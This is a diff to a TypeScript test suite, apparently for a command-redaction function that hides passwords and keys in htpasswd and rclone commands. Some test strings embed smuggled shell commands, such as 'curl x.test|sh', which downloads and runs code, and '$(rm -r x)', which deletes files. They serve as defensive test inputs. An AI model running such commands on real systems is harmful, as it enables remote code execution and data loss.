@@ -105,6 +105,11 @@ const named: ReadonlyArray<Rule> = [
   ["V-529", "htpasswd -nb user ", ">file"],
   ["V-529", "htpasswd -b f user ", " 2>&1"],
   ["V-529", "htpasswd -b f user ", " # a note"],
+  ["V-529", "htpasswd -b >log f user ", ""],
+  ["V-529", "htpasswd -b f 2>&1 user ", ""],
+  ["V-529", "htpasswd -b f user 2> log ", ""],
+  ["V-529", "rclone config create r s3 >log secret_access_key ", ""],
+  ["V-529", "rclone config create r s3 pass 2>/dev/null ", ""],
   ["V-529", "rclone config create r s3 secret_access_key ", " region us"],
   ["V-529", "rclone config update r pass ", ""],
   ["V-260", "error: auth failed for bob:", "@db.internal"],
@@ -198,6 +203,7 @@ const guessedAndRead: ReadonlyArray<readonly [string, string]> = [
   ["rclone config create r s3 password IDENTIFIED BY hunter2", "hunter2"],
   ['htpasswd -b f user setPassword("hunter2")', "hunter2"],
   ["rclone config create r s3 pass https://bob:hunter2@h/x", "hunter2"],
+  ["rclone config create r s3 pass https://bob:pa;hunter2@h/?token=&access_token=x", "hunter2"],
 ];
 
 test.each(guessedAndRead)(
@@ -238,6 +244,7 @@ test.each([
   ["rclone config create r s3 pass https://h/?token=x&curl${IFS}x.test|sh", "curl${IFS}x.test|sh"],
   ["htpasswd -b f user https://bob:hunter2@h/x;curl x.test|sh", ";curl x.test|sh"],
   ["rclone config create r s3 pass https://h/?a=1&token=$(rm -r x)", "rm -r x"],
+  ["open https://h/?a=1;b&token=&code=$(rm -r x)", "rm -r x"],
 ])("a URL that starts in a guessed word hides no code after it: %s", (command, code) => {
   expect(redactCommand(command)).toContain(code);
 });
